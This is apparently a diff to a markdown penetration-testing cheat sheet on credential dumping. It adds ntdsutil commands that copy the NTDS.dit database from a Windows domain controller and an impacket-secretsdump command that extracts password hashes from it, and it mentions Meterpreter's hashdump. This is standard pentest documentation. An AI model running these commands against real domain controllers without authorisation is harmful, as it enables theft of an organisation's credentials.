@@ -19,7 +19,17 @@ Make sure the password policy does not lock account after several login fails.
 Use `hashdump` or `smart_hashdump`
 
 ### From NTDS.dit
-The simpliest:
+NTDS.dit is a file designed to domain controller replication. It contains all the internal configuration and can be parsed.  
+To create this file you need an administrator/SYSTEM access to domaine controller and a powershell:
+```
+C:\>ntdsutil
+ntdsutil: activate instance ntds
+ntdsutil: ifm
+ifm: create full c:\pentest
+ifm: quit
+ntdsutil: quit
+``` 
+Then copy the ntds.dit file on your linux system and run:
 ```
 impacket-secretsdump -system <PATH_TO_SYSTEM_FILE> -ntds <PATH_TO_ntds.dit_FILE> LOCAL > hashes
 ```
